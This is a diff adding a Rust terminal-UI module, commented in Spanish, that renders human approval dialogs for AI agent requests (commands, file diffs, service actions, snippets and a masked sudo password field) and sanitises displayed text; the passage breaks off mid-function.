@@ -1,0 +1,1551 @@
+//! Pintado de los diálogos de aprobación de las peticiones de agente (informe
+//! de la Fase 18, §6.4 y §6.5): la orden entera, la escritura con su diff, la
+//! acción de servicio y el snippet con su comando resuelto, más la contraseña de
+//! sudo, el motivo del rechazo y los estados de espera.
+//!
+//! Se deriva todo del área en cada pintado (T45):
+//!
+//! - ancho de 80 o más: cabecera en dos columnas y teclas completas;
+//! - por debajo (`ESTRECHO_APROBACION`): cabecera en una línea, teclas cortas y
+//!   las líneas menos importantes se pierden antes de quitar sitio a lo que se
+//!   aprueba (cada línea lleva su prioridad);
+//! - a 40×12 caben la cabecera, unas pocas líneas de la orden o del diff, la
+//!   contraseña de sudo si hace falta y las teclas.
+//!
+//! La orden, el diff y el comando se pintan **virtualizados**: solo los
+//! renglones que se ven (un diff puede pasar de un megabyte). Cada línea larga se
+//! parte en renglones **por columnas, no por caracteres** (un carácter ancho,
+//! como un ideograma o un emoji, ocupa dos y, si no cabe, pasa al renglón
+//! siguiente; `↪` marca la continuación), sin perder nada: lo que se aprueba se
+//! ve entero con el desplazamiento, que va **de renglón en renglón**, así que
+//! también una sola línea más alta que la región se puede recorrer. Todo lo que
+//! llega del agente o del host se sanea al pintar: los caracteres de control y
+//! las marcas que reordenan, esconden texto o no pintan nada (dirección, ancho
+//! cero, selectores, rellenos en blanco) se enseñan como un símbolo, nunca se
+//! mandan a la terminal, y un símbolo que la terminal no pintaría (ancho 0)
+//! sale como `�`: nada desaparece sin marca.
+//!
+//! La ventana de desplazamiento se registra como `Lista::Modal` con `filas` = los
+//! renglones de la región y `total` = todos los renglones del texto, de modo que
+//! las teclas calculan el máximo como `total - filas`
+//! (`App::desplazar_aprobacion`).
+
+use ratatui::buffer::CellWidth;
+use ratatui::layout::Rect;
+use ratatui::style::{Modifier, Style};
+use ratatui::text::{Line, Span};
+use ratatui::widgets::{Block, Borders, Clear, Paragraph};
+use ratatui::Frame;
+
+use crate::agentes::peticiones::{DetallePeticionAgente, NecesidadSudo};
+use crate::app::agentes::es_marca_peligrosa;
+use crate::app::agentes_aprobacion::{
+    DialogoAprobacion, FaseAprobacion, MOTIVO_MAXIMO, PLAZO_RESPUESTA,
+};
+use crate::app::App;
+use crate::tema::Tema;
+use crate::ui::centrar;
+use crate::ui::dialogos::{envolver, indicador, linea_ascii, medidas, teclas};
+use crate::ui::disposicion::{
+    self, Disposicion, Lista, Minimo, Tamano, VentanaLista, ANCHO_MAX_DIALOGO,
+};
+
+/// Ancho deseado del diálogo (encoge al área).
+const ANCHO: u16 = ANCHO_MAX_DIALOGO;
+/// Por debajo de este ancho, el modo estrecho (T45).
+pub const ESTRECHO_APROBACION: u16 = 80;
+/// Filas mínimas de la orden o el diff.
+const REGION_MINIMA: usize = 3;
+/// Alto desde el que hay márgenes y líneas de separación.
+const ALTO_CON_MARGENES: usize = 16;
+const ALTO_CON_REGLAS: usize = 14;
+/// Columnas del margen izquierdo de la orden y el diff (`↪` marca la
+/// continuación de una línea partida).
+const CANAL: usize = 2;
+/// Tope de caracteres de un dato suelto (agente, ruta, host...) al pintarlo.
+const TOPE_DATO: usize = 300;
+
+/// Tamaño mínimo del diálogo de aprobación (T45).
+pub fn minimo(_dialogo: &DialogoAprobacion) -> Minimo {
+    Minimo {
+        tamano: Tamano {
+            cols: 40,
+            filas: 12,
+        },
+        exige: "aprobación de agente",
+    }
+}
+
+pub fn dibujar(
+    marco: &mut Frame,
+    area: Rect,
+    app: &App,
+    dialogo: &DialogoAprobacion,
+    disp: &mut Disposicion,
+) {
+    let tema = &app.tema;
+    let estrecho = area.width < ESTRECHO_APROBACION;
+    let ahora = chrono::Utc::now().timestamp();
+    let plano = plano(dialogo, tema, estrecho, ahora);
+    pintar(marco, area, tema, plano, disp);
+}
+
+// ------------------------------------------------------------------ saneado
+
+/// Un texto que llega del agente o del host, listo para pintar: los caracteres
+/// de control salen como su símbolo (`␛`), los de dirección, ancho cero y demás
+/// marcas que esconden texto o no pintan nada (`es_marca_peligrosa`, la única
+/// lista de la vista) como `�`, y el tabulador, como cuatro espacios. Un símbolo
+/// que la terminal no pintaría (de ancho 0 aunque no esté en la lista) también
+/// sale como `�`. En ASCII, sin glifos Unicode.
+pub fn sanear_linea(texto: &str, ascii: bool) -> String {
+    let mut limpio = String::with_capacity(texto.len());
+    for caracter in texto.chars() {
+        match caracter {
+            '\t' => limpio.push_str("    "),
+            c if u32::from(c) < 0x20 => {
+                limpio.push(char::from_u32(0x2400 + u32::from(c)).unwrap_or('\u{fffd}'));
+            }
+            '\u{7f}' => limpio.push('\u{2421}'),
+            '\u{80}'..='\u{9f}' => limpio.push('\u{fffd}'),
+            c if es_marca_peligrosa(c) => limpio.push('\u{fffd}'),
+            otro => limpio.push(otro),
+        }
+    }
+    let limpio = if ascii {
+        disposicion::texto_ascii(&limpio)
+    } else {
+        limpio
+    };
+    marcar_sin_ancho(limpio, ascii)
+}
+
+/// Lo que se pone donde la terminal no pintaría nada.
+fn marca_de_hueco(ascii: bool) -> &'static str {
+    if ascii {
+        "?"
+    } else {
+        "\u{fffd}"
+    }
+}
+
+/// ¿Es una línea en la que cada carácter ocupa exactamente una columna y
+/// ninguno se pega al anterior (ASCII imprimible, Latin-1 sin el guion blando y
+/// las extensiones latinas, hasta antes de las marcas combinantes)? Es el
+/// camino rápido del troceo: ahí contar caracteres es contar columnas.
+fn es_de_una_columna(linea: &str) -> bool {
+    linea
+        .chars()
+        .all(|caracter| matches!(caracter, ' '..='~' | '\u{a0}'..='\u{ac}' | '\u{ae}'..='\u{2ff}'))
+}
+
+/// Cada símbolo (grafema) de una línea, con las columnas que le da el búfer de
+/// ratatui al pintarlo: así se mide lo mismo que se pinta. Los símbolos de
+/// ancho 0 se saltan (ratatui los descarta): quien quiera marcarlos los pasa
+/// por `marcar_sin_ancho`.
+fn por_simbolos(linea: &str, mut cada: impl FnMut(&str, usize)) {
+    let span = Span::raw(linea);
+    for grafema in span.styled_graphemes(Style::default()) {
+        cada(grafema.symbol, usize::from(grafema.symbol.cell_width()));
+    }
+}
+
+/// Cambia por `�` (`?` en ASCII) los símbolos que ratatui no pintaría (ancho 0):
+/// un combinante suelto, un relleno de hangul... Nada desaparece sin marca.
+fn marcar_sin_ancho(texto: String, ascii: bool) -> String {
+    if es_de_una_columna(&texto) {
+        return texto;
+    }
+    let mut marcado = String::with_capacity(texto.len());
+    por_simbolos(&texto, |simbolo, columnas| {
+        marcado.push_str(if columnas == 0 {
+            marca_de_hueco(ascii)
+        } else {
+            simbolo
+        });
+    });
+    marcado
+}
+
+/// Un dato suelto saneado y acotado a una línea.
+fn dato(texto: &str, ascii: bool) -> String {
+    let acotado: String = texto.chars().take(TOPE_DATO).collect();
+    let mut limpio = sanear_linea(&acotado, ascii);
+    if texto.chars().count() > TOPE_DATO {
+        limpio.push_str(if ascii { "~" } else { "…" });
+    }
+    limpio
+}
+
+/// Recorre una línea saneada símbolo a símbolo, partida en renglones de `ancho`
+/// columnas: avisa de cada símbolo y de si abre un renglón. Un símbolo ancho que
+/// no cabe en lo que queda del renglón abre el siguiente; uno que no cabe ni
+/// solo en un renglón (o que no ocupa ninguna columna) sale como `�`, de modo
+/// que ningún renglón pasa de `ancho` y ningún símbolo se pierde.
+fn recorrer_renglones(linea: &str, ancho: usize, mut cada: impl FnMut(&str, bool)) {
+    let mut usado = 0;
+    let mut abierto = false;
+    por_simbolos(linea, |simbolo, columnas| {
+        let (simbolo, columnas) = if columnas == 0 || columnas > ancho {
+            (marca_de_hueco(false), 1)
+        } else {
+            (simbolo, columnas)
+        };
+        let nuevo = !abierto || usado + columnas > ancho;
+        if nuevo {
+            usado = 0;
+            abierto = true;
+        }
+        usado += columnas;
+        cada(simbolo, nuevo);
+    });
+}
+
+/// Renglones que ocupa una línea (ya saneada) en `ancho` columnas de texto.
+fn renglones_de(linea_saneada: &str, ancho: usize) -> usize {
+    let ancho = ancho.max(1);
+    if es_de_una_columna(linea_saneada) {
+        return linea_saneada.chars().count().div_ceil(ancho).max(1);
+    }
+    let mut renglones = 0;
+    recorrer_renglones(linea_saneada, ancho, |_, nuevo| {
+        renglones += usize::from(nuevo);
+    });
+    renglones.max(1)
+}
+
+/// Renglones que ocupa una línea tal como llega, sin sanearla si no hace falta
+/// (así contar las líneas de un diff enorme no reserva memoria por cada una).
+fn renglones_de_cruda(linea: &str, ancho: usize, ascii: bool) -> usize {
+    if (!ascii || linea.is_ascii()) && es_de_una_columna(linea) {
+        return renglones_de(linea, ancho);
+    }
+    renglones_de(&sanear_linea(linea, ascii), ancho)
+}
+
+/// Parte una línea saneada en trozos de como mucho `ancho` columnas.
+fn trocear(linea: &str, ancho: usize) -> Vec<String> {
+    let ancho = ancho.max(1);
+    if linea.is_empty() {
+        return vec![String::new()];
+    }
+    if es_de_una_columna(linea) {
+        let caracteres: Vec<char> = linea.chars().collect();
+        return caracteres
+            .chunks(ancho)
+            .map(|trozo| trozo.iter().collect())
+            .collect();
+    }
+    let mut trozos: Vec<String> = Vec::new();
+    recorrer_renglones(linea, ancho, |simbolo, nuevo| {
+        if nuevo {
+            trozos.push(String::new());
+        }
+        if let Some(ultimo) = trozos.last_mut() {
+            ultimo.push_str(simbolo);
+        }
+    });
+    trozos
+}
+
+/// Las columnas que ocupa un texto ya saneado (para alinear columnas).
+fn columnas_de(texto: &str) -> usize {
+    if es_de_una_columna(texto) {
+        return texto.chars().count();
+    }
+    let mut total = 0;
+    por_simbolos(texto, |_, columnas| total += columnas);
+    total
+}
+
+// -------------------------------------------------------------------- plano
+
+/// Qué se desplaza.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Clase {
+    Orden,
+    Diff,
+    Comando,
+}
+
+/// La orden, el diff o el comando, con lo que hace falta para pintarlo.
+struct Region<'a> {
+    etiqueta: Option<Line<'static>>,
+    texto: &'a str,
+    clase: Clase,
+    /// Primer renglón que se pidió ver (se ajusta al máximo al pintar).
+    inicio: usize,
+}
+
+/// Una línea con su prioridad: cuando no cabe todo, se pierden primero las de
+/// número mayor. Las de prioridad 0 nunca se pierden.
+type LineaConPrioridad = (u8, Line<'static>);
+
+struct Plano<'a> {
+    titulo: String,
+    peligro: bool,
+    cabecera: Vec<LineaConPrioridad>,
+    region: Option<Region<'a>>,
+    pie: Vec<LineaConPrioridad>,
+}
+
+fn tenue(texto: impl Into<String>, tema: &Tema) -> Line<'static> {
+    Line::from(Span::styled(
+        texto.into(),
+        Style::default().fg(tema.paleta.inactivo),
+    ))
+}
+
+fn normal(texto: impl Into<String>, tema: &Tema) -> Line<'static> {
+    Line::from(Span::styled(
+        texto.into(),
+        Style::default().fg(tema.paleta.texto),
+    ))
+}
+
+fn en_acento(texto: impl Into<String>, tema: &Tema) -> Line<'static> {
+    Line::from(Span::styled(
+        texto.into(),
+        Style::default()
+            .fg(tema.paleta.acento)
+            .add_modifier(Modifier::BOLD),
+    ))
+}
+
+fn en_critico(texto: impl Into<String>, tema: &Tema) -> Line<'static> {
+    Line::from(Span::styled(
+        texto.into(),
+        Style::default()
+            .fg(tema.paleta.critico)
+            .add_modifier(Modifier::BOLD),
+    ))
+}
+
+fn en_correcto(texto: impl Into<String>, tema: &Tema) -> Line<'static> {
+    Line::from(Span::styled(
+        texto.into(),
+        Style::default().fg(tema.paleta.correcto),
+    ))
+}
+
+/// `etiqueta valor` con la etiqueta tenue y el valor normal.
+fn par(etiqueta: &str, valor: &str, tema: &Tema) -> Vec<Span<'static>> {
+    vec![
+        Span::styled(
+            format!("{etiqueta:<8}"),
+            Style::default().fg(tema.paleta.inactivo),
+        ),
+        Span::styled(valor.to_string(), Style::default().fg(tema.paleta.texto)),
+    ]
+}
+
+/// Dos pares en dos columnas (`Host   web-01      Nivel  shell`).
+fn dos_columnas(
+    (etiqueta_a, valor_a): (&str, &str),
+    (etiqueta_b, valor_b): (&str, &str),
+    columna: usize,
+    tema: &Tema,
+) -> Line<'static> {
+    let mut spans = par(etiqueta_a, valor_a, tema);
+    let largo: usize = 8 + columnas_de(valor_a);
+    if largo < columna {
+        spans.push(Span::raw(" ".repeat(columna - largo)));
+    } else {
+        spans.push(Span::raw("   "));
+    }
+    spans.extend(par(etiqueta_b, valor_b, tema));
+    Line::from(spans)
+}
+
+/// «hace 40 s» / «hace 3 min», sin segundos pasado el primer minuto.
+fn hace(segundos: i64) -> String {
+    match segundos {
+        s if s < 60 => "hace menos de 1 min".to_string(),
+        s if s < 3600 => format!("hace {} min", s / 60),
+        s => format!("hace {} h", s / 3600),
+    }
+}
+
+/// «caduca en 9 min» / «caducada».
+fn caduca(segundos: i64) -> String {
+    match segundos {
+        s if s <= 0 => "caducada".to_string(),
+        s if s < 60 => "caduca en menos de 1 min".to_string(),
+        s => format!("caduca en {} min", s / 60),
+    }
+}
+
+/// Bytes en la unidad que toque, con coma decimal (`1,2 KiB`).
+fn tamano(bytes: u64) -> String {
+    const KIB: u64 = 1024;
+    const MIB: u64 = 1024 * 1024;
+    let con_coma = |valor: f64| format!("{valor:.1}").replace('.', ",");
+    if bytes < KIB {
+        format!("{bytes} B")
+    } else if bytes < MIB {
+        format!("{} KiB", con_coma(bytes as f64 / KIB as f64))
+    } else {
+        format!("{} MiB", con_coma(bytes as f64 / MIB as f64))
+    }
+}
+
+/// `4f9c…e21a` de un SHA-256 largo.
+fn abreviar_suma(suma: &str, ascii: bool) -> String {
+    let suma = dato(suma, ascii);
+    let caracteres: Vec<char> = suma.chars().collect();
+    if caracteres.len() <= 12 {
+        return suma;
+    }
+    let inicio: String = caracteres[..4].iter().collect();
+    let fin: String = caracteres[caracteres.len() - 4..].iter().collect();
+    format!("{inicio}{}{fin}", if ascii { "~" } else { "…" })
+}
+
+/// Los datos de un detalle que se enseñan en cada forma de diálogo.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Forma {
+    Orden,
+    Escritura,
+    Snippet,
+    Servicio,
+    Otra,
+}
+
+fn forma_de(detalle: &DetallePeticionAgente) -> Forma {
+    if detalle.orden.is_some() {
+        Forma::Orden
+    } else if detalle.ruta.is_some() || detalle.diff.is_some() {
+        Forma::Escritura
+    } else if detalle.snippet.is_some() || detalle.comando.is_some() {
+        Forma::Snippet
+    } else if detalle.objetivo.is_some() || detalle.accion.is_some() {
+        Forma::Servicio
+    } else {
+        Forma::Otra
+    }
+}
+
+fn texto_de_sudo(necesidad: NecesidadSudo) -> &'static str {
+    match necesidad {
+        NecesidadSudo::No => "no",
+        NecesidadSudo::SinClave => "sí · sudo -n vale",
+        NecesidadSudo::ConClave => "sí · pide contraseña",
+    }
+}
+
+/// La cabecera de cada forma de diálogo.
+fn cabecera_de(
+    detalle: &DetallePeticionAgente,
+    forma: Forma,
+    estrecho: bool,
+    tema: &Tema,
+) -> Vec<LineaConPrioridad> {
+    let ascii = tema.ascii;
+    let host = dato(&detalle.host, ascii);
+    let nivel = dato(&detalle.nivel, ascii);
+    let sudo = texto_de_sudo(detalle.sudo);
+    let punto = tema.glifos.punto_medio;
+    let mut lineas: Vec<LineaConPrioridad> = Vec::new();
+    match forma {
+        Forma::Orden => {
+            let plazo = detalle
+                .plazo_seg
+                .map_or_else(|| "—".to_string(), |segundos| format!("{segundos} s"));
+            let plazo = if ascii {
+                plazo.replace('—', "-")
+            } else {
+                plazo
+            };
+            if estrecho {
+                lineas.push((
+                    0,
+                    normal(
+                        format!(
+                            "{host} {punto} {nivel} {punto} sudo {} {punto} {plazo}",
+                            if detalle.sudo == NecesidadSudo::No {
+                                "no"
+                            } else {
+                                "sí"
+                            }
+                        ),
+                        tema,
+                    ),
+                ));
+            } else {
+                lineas.push((
+                    0,
+                    dos_columnas(("Host", &host), ("Nivel", &nivel), 36, tema),
+                ));
+                lineas.push((0, dos_columnas(("sudo", sudo), ("Plazo", &plazo), 36, tema)));
+            }
+        }
+        Forma::Escritura => {
+            let ruta = detalle.ruta.as_deref().map(|ruta| dato(ruta, ascii));
+            lineas.push((
+                0,
+                Line::from(vec![
+                    Span::styled(format!("{host}:"), Style::default().fg(tema.paleta.acento)),
+                    Span::styled(
+                        ruta.unwrap_or_default(),
+                        Style::default()
+                            .fg(tema.paleta.texto)
+                            .add_modifier(Modifier::BOLD),
+                    ),
+                ]),
+            ));
+            if let Some(cabecera) = &detalle.cabecera {
+                lineas.push((1, normal(dato(cabecera, ascii), tema)));
+            }
+            let antes = detalle
+                .bytes_antes
+                .map_or_else(|| "nuevo".to_string(), tamano);
+            let despues = detalle.bytes_despues.map_or_else(String::new, tamano);
+            let flecha = if ascii { "->" } else { "→" };
+            lineas.push((
+                1,
+                normal(
+                    if estrecho {
+                        format!("{antes} {flecha} {despues} {punto} {nivel}")
+                    } else {
+                        format!("{antes} {flecha} {despues} {punto} nivel {nivel}")
+                    },
+                    tema,
+                ),
+            ));
+            if let Some(suma) = &detalle.sha256_actual {
+                lineas.push((
+                    3,
+                    tenue(
+                        format!("SHA-256 actual {}", abreviar_suma(suma, ascii)),
+                        tema,
+                    ),
+                ));
+            }
+        }
+        Forma::Snippet | Forma::Servicio | Forma::Otra => {
+            if estrecho {
+                lineas.push((0, normal(format!("{host} {punto} {nivel}"), tema)));
+            } else {
+                lineas.push((
+                    0,
+                    dos_columnas(("Host", &host), ("Nivel", &nivel), 36, tema),
+                ));
+            }
+            match forma {
+                Forma::Snippet => {
+                    if let Some(nombre) = &detalle.snippet {
+                        lineas.push((0, Line::from(par("Snippet", &dato(nombre, ascii), tema))));
+                    }
+                }
+                Forma::Servicio => {
+                    if let Some(accion) = &detalle.accion {
+                        lineas.push((0, Line::from(par("Acción", &dato(accion, ascii), tema))));
+                    }
+                    if let Some(objetivo) = &detalle.objetivo {
+                        lineas.push((0, Line::from(par("Sobre", &dato(objetivo, ascii), tema))));
+                    }
+                }
+                _ => lineas.push((1, tenue("(sin más detalle)", tema))),
+            }
+        }
+    }
+    lineas
+}
+
+/// La orden, el diff o el comando, con su etiqueta.
+fn region_de<'a>(
+    dialogo: &'a DialogoAprobacion,
+    detalle: &'a DetallePeticionAgente,
+    forma: Forma,
+    tema: &Tema,
+) -> Option<Region<'a>> {
+    let (texto, clase, etiqueta) = match forma {
+        Forma::Orden => (detalle.orden.as_deref()?, Clase::Orden, "Orden:"),
+        Forma::Escritura => (
+            detalle.diff.as_deref().unwrap_or(""),
+            Clase::Diff,
+            "Cambios:",
+        ),
+        Forma::Snippet => (detalle.comando.as_deref()?, Clase::Comando, "Comando:"),
+        Forma::Servicio | Forma::Otra => return None,
+    };
+    Some(Region {
+        etiqueta: Some(en_acento(etiqueta, tema)),
+        texto,
+        clase,
+        inicio: dialogo.desplazamiento,
+    })
+}
+
+/// `[ ••••┃ ]` de un campo enmascarado.
+fn campo_secreto(dialogo: &DialogoAprobacion, activo: bool, tema: &Tema) -> Vec<Span<'static>> {
+    let marca = if tema.ascii { '*' } else { '•' };
+    let cursor = if tema.ascii { '|' } else { '\u{2503}' };
+    let largo = dialogo.sudo.campo.longitud();
+    let mut texto = String::new();
+    for indice in 0..largo {
+        if activo && indice == dialogo.sudo.campo.cursor() {
+            texto.push(cursor);
+        }
+        texto.push(marca);
+    }
+    if activo && dialogo.sudo.campo.cursor() >= largo {
+        texto.push(cursor);
+    }
+    let guias = Style::default().fg(tema.paleta.acento);
+    vec![
+        Span::styled("[ ", guias),
+        Span::styled(texto, Style::default().fg(tema.paleta.texto)),
+        Span::styled(" ]", guias),
+    ]
+}
+
+/// Las líneas del pie sobre la contraseña de sudo.
+fn pie_de_sudo(
+    dialogo: &DialogoAprobacion,
+    detalle: &DetallePeticionAgente,
+    estrecho: bool,
+    tema: &Tema,
+) -> Vec<LineaConPrioridad> {
+    let sudo = &dialogo.sudo;
+    let mut lineas: Vec<LineaConPrioridad> = Vec::new();
+    let marca = if tema.ascii { "+" } else { "✓" };
+    match detalle.sudo {
+        NecesidadSudo::No => {}
+        NecesidadSudo::SinClave => {
+            lineas.push((
+                2,
+                tenue(
+                    format!(
+                        "sudo -n vale en {}: no hace falta contraseña.",
+                        dato(&detalle.host, tema.ascii)
+                    ),
+                    tema,
+                ),
+            ));
+        }
+        NecesidadSudo::ConClave => {
+            if sudo.comprobando() {
+                lineas.push((0, en_acento("sudo  comprobando la contraseña…", tema)));
+            } else if sudo.comprobada() {
+                lineas.push((
+                    1,
+                    en_correcto(format!("sudo  {marca} contraseña comprobada"), tema),
+                ));
+            } else if sudo.en_memoria {
+                lineas.push((
+                    1,
+                    en_correcto(format!("sudo  {marca} contraseña en memoria"), tema),
+                ));
+            } else if !sudo.bloqueado {
+                let etiqueta = if estrecho {
+                    "Clave sudo "
+                } else {
+                    "Contraseña de sudo  "
+                };
+                let mut spans = vec![Span::styled(
+                    etiqueta,
+                    if sudo.foco {
+                        Style::default()
+                            .fg(tema.paleta.acento)
+                            .add_modifier(Modifier::BOLD)
+                    } else {
+                        Style::default().fg(tema.paleta.inactivo)
+                    },
+                )];
+                spans.extend(campo_secreto(dialogo, sudo.foco, tema));
+                if !estrecho {
+                    spans.push(Span::styled(
+                        "  (no la verá el agente)",
+                        Style::default().fg(tema.paleta.inactivo),
+                    ));
+                }
+                lineas.push((0, Line::from(spans)));
+            }
+            if let Some(error) = &sudo.error {
+                lineas.push((0, en_critico(dato(error, tema.ascii), tema)));
+            }
+        }
+    }
+    lineas
+}
+
+/// «Pedida hace 40 s · caduca en 9 min».
+fn linea_de_edad(detalle: &DetallePeticionAgente, ahora: i64, tema: &Tema) -> LineaConPrioridad {
+    (
+        3,
+        tenue(
+            format!(
+                "Pedida {} {} {}",
+                hace(ahora.saturating_sub(detalle.creada_epoca)),
+                tema.glifos.punto_medio,
+                caduca(detalle.caduca_epoca.saturating_sub(ahora))
+            ),
+            tema,
+        ),
+    )
+}
+
+fn plano<'a>(dialogo: &'a DialogoAprobacion, tema: &Tema, estrecho: bool, ahora: i64) -> Plano<'a> {
+    let ascii = tema.ascii;
+    let Some(detalle) = dialogo.detalle.as_deref() else {
+        // Esperando el detalle.
+        return Plano {
+            titulo: "APROBAR · petición de agente".to_string(),
+            peligro: false,
+            cabecera: vec![(0, tenue("leyendo la petición…", tema))],
+            region: None,
+            pie: vec![(0, teclas(&[("Esc", "cerrar")], tema))],
+        };
+    };
+    let forma = forma_de(detalle);
+    let punto = tema.glifos.punto_medio;
+    let verbo = if dialogo.fase == FaseAprobacion::Lectura {
+        "DETALLE"
+    } else {
+        "APROBAR"
+    };
+    let titulo = format!(
+        "{verbo} {punto} {} {punto} {}",
+        dato(&detalle.agente, ascii),
+        dato(&detalle.herramienta, ascii)
+    );
+    let mut cabecera = cabecera_de(detalle, forma, estrecho, tema);
+    let mut region = region_de(dialogo, detalle, forma, tema);
+    let mut pie: Vec<LineaConPrioridad> = Vec::new();
+    // Obsoleto (la petición ya no está pendiente y el diálogo sigue abierto
+    // porque se escribía en él): se enseña lo que era, para leerlo, con la
+    // razón en rojo y solo las teclas de cerrar. Sea cual sea la fase en que
+    // estaba.
+    if let Some(razon) = &dialogo.obsoleta {
+        cabecera.retain(|(prioridad, _)| *prioridad <= 1);
+        pie.push((0, en_critico(dato(razon, ascii), tema)));
+        pie.push((
+            1,
+            normal(
+                "No se puede aprobar ni rechazar. Lo que escribías se ha descartado: no se envió \
+                 nada.",
+                tema,
+            ),
+        ));
+        let mut pares: Vec<(&str, &str)> = Vec::new();
+        if region.is_some() {
+            pares.push(("↑↓", "mover"));
+        }
+        pares.push(if estrecho {
+            ("Esc ↵", "cerrar")
+        } else {
+            ("Esc ↵", "cerrar sin hacer nada")
+        });
+        pie.push((0, teclas(&pares, tema)));
+        return Plano {
+            titulo: format!(
+                "YA NO PENDIENTE {punto} {} {punto} {}",
+                dato(&detalle.agente, ascii),
+                dato(&detalle.herramienta, ascii)
+            ),
+            peligro: true,
+            cabecera,
+            region,
+            pie,
+        };
+    }
+    match dialogo.fase {
+        FaseAprobacion::Cargando => {}
+        FaseAprobacion::Revisando => {
+            pie.extend(pie_de_sudo(dialogo, detalle, estrecho, tema));
+            pie.push(linea_de_edad(detalle, ahora, tema));
+            let mut pares: Vec<(&str, &str)> = vec![("Ctrl+K", "aprobar")];
+            pares.push(if estrecho {
+                ("x", "rechazar")
+            } else {
+                ("x", "rechazar con motivo")
+            });
+            if region.is_some() {
+                pares.push(if estrecho {
+                    ("↑↓", "mover")
+                } else {
+                    ("↑↓ PgUp PgDn", "desplazar")
+                });
+            }
+            if dialogo.sudo.campo_visible() {
+                pares.push(if dialogo.sudo.foco {
+                    ("↵", "comprobar")
+                } else {
+                    ("Tab", "contraseña")
+                });
+            }
+            pares.push(if estrecho {
+                ("Esc", "luego")
+            } else {
+                ("Esc", "más tarde")
+            });
+            pie.push((0, teclas(&pares, tema)));
+        }
+        FaseAprobacion::Motivo => {
+            // Solo la cabecera mínima y el campo del motivo.
+            cabecera.retain(|(prioridad, _)| *prioridad == 0);
+            region = None;
+            let largo = dialogo.motivo.texto.chars().count();
+            let mut spans = vec![Span::styled(
+                "Motivo ",
+                Style::default()
+                    .fg(tema.paleta.acento)
+                    .add_modifier(Modifier::BOLD),
+            )];
+            let guias = Style::default().fg(tema.paleta.acento);
+            spans.push(Span::styled("[ ", guias));
+            spans.push(
+                dialogo
+                    .motivo
+                    .span(true, Style::default().fg(tema.paleta.texto)),
+            );
+            spans.push(Span::styled(" ]", guias));
+            pie.push((
+                1,
+                normal(
+                    "El agente recibe el motivo tal cual (opcional): «usa reload, no restart».",
+                    tema,
+                ),
+            ));
+            pie.push((0, Line::from(spans)));
+            pie.push((2, tenue(format!("{largo}/{MOTIVO_MAXIMO}"), tema)));
+            pie.push((
+                0,
+                teclas(
+                    if estrecho {
+                        &[("↵", "rechazar"), ("Esc", "volver")]
+                    } else {
+                        &[("↵", "rechazar"), ("Esc", "volver sin rechazar")]
+                    },
+                    tema,
+                ),
+            ));
+        }
+        FaseAprobacion::PideSudo => {
+            region = None;
+            cabecera.retain(|(prioridad, _)| *prioridad <= 1);
+            pie.push((
+                1,
+                normal(
+                    format!(
+                        "Esta petición delibera (MAGI) y antes hace falta la contraseña de sudo de {}.",
+                        dato(&detalle.host, ascii)
+                    ),
+                    tema,
+                ),
+            ));
+            pie.extend(pie_de_sudo(dialogo, detalle, estrecho, tema));
+            pie.push(linea_de_edad(detalle, ahora, tema));
+            pie.push((
+                0,
+                teclas(
+                    if estrecho {
+                        &[("↵", "comprobar"), ("Esc", "luego")]
+                    } else {
+                        &[("↵", "comprobar y deliberar"), ("Esc", "más tarde")]
+                    },
+                    tema,
+                ),
+            ));
+        }
+        FaseAprobacion::Aprobando | FaseAprobacion::Rechazando => {
+            let texto = if dialogo.fase == FaseAprobacion::Aprobando {
+                "aprobando… esperando al servidor"
+            } else {
+                "rechazando… esperando al servidor"
+            };
+            pie.push((0, en_acento(texto, tema)));
+            let mut pares: Vec<(&str, &str)> = Vec::new();
+            if region.is_some() {
+                pares.push(("↑↓", "mover"));
+            }
+            if dialogo.espera_vencida() {
+                pares.push(("Esc", "cerrar"));
+            } else {
+                // No se puede soltar una resolución que ya salió.
+                pie.push((
+                    2,
+                    tenue(
+                        format!(
+                            "Si no contesta en {} s, Esc cierra.",
+                            PLAZO_RESPUESTA.as_secs()
+                        ),
+                        tema,
+                    ),
+                ));
+            }
+            if !pares.is_empty() {
+                pie.push((0, teclas(&pares, tema)));
+            }
+        }
+        FaseAprobacion::Lectura => {
+            pie.push((
+                0,
+                teclas(
+                    if estrecho {
+                        &[("↑↓", "mover"), ("Esc", "volver")]
+                    } else {
+                        &[
+                            ("↑↓ PgUp PgDn", "desplazar"),
+                            ("Esc", "volver a la deliberación"),
+                        ]
+                    },
+                    tema,
+                ),
+            ));
+        }
+    }
+    Plano {
+        titulo,
+        peligro: false,
+        cabecera,
+        region,
+        pie,
+    }
+}
+
+// ------------------------------------------------------------------ pintado
+
+/// La línea de la región en su estilo (el diff, en colores).
+fn estilo_de(linea: &str, clase: Clase, tema: &Tema) -> Style {
+    let color = match clase {
+        Clase::Orden | Clase::Comando => tema.paleta.texto,
+        Clase::Diff => {
+            if linea.starts_with("+++") || linea.starts_with("---") {
+                tema.paleta.inactivo
+            } else if linea.starts_with("@@") {
+                tema.paleta.acento
+            } else if linea.starts_with('+') {
+                tema.paleta.correcto
+            } else if linea.starts_with('-') {
+                tema.paleta.critico
+            } else {
+                tema.paleta.texto
+            }
+        }
+    };
+    Style::default().fg(color)
+}
+
+/// Renglones que ocupa el texto entero en `ancho` columnas: lo que el
+/// desplazamiento recorre. Cada línea se cuenta una vez y sin reservar memoria
+/// salvo las que hay que sanear.
+fn renglones_del_texto(texto: &str, ancho: usize, ascii: bool) -> usize {
+    texto
+        .lines()
+        .map(|linea| renglones_de_cruda(linea, ancho, ascii))
+        .sum()
+}
+
+/// El inicio más alto al que se puede bajar: el que deja a la vista hasta el
+/// último renglón, de `filas` que caben.
+fn inicio_maximo(total: usize, filas: usize) -> usize {
+    total.saturating_sub(filas)
+}
+
+/// Renglones que pide el texto desde su primera línea, sin pasar de `tope` (para
+/// dimensionar el diálogo: solo mira las líneas que hagan falta).
+fn filas_previstas(texto: &str, ancho: usize, tope: usize, ascii: bool) -> usize {
+    let mut filas = 0;
+    for linea in texto.lines() {
+        filas += renglones_de_cruda(linea, ancho, ascii);
+        if filas >= tope {
+            return tope;
+        }
+    }
+    filas
+}
+
+/// Pinta los renglones visibles desde el renglón `inicio` (el primero del texto
+/// es el 0): hasta llenar `filas`. Las líneas anteriores solo se cuentan.
+fn renglones_visibles(
+    texto: &str,
+    clase: Clase,
+    inicio: usize,
+    filas: usize,
+    ancho: usize,
+    tema: &Tema,
+) -> Vec<Line<'static>> {
+    let ascii = tema.ascii;
+    let hueco = ancho.saturating_sub(CANAL).max(1);
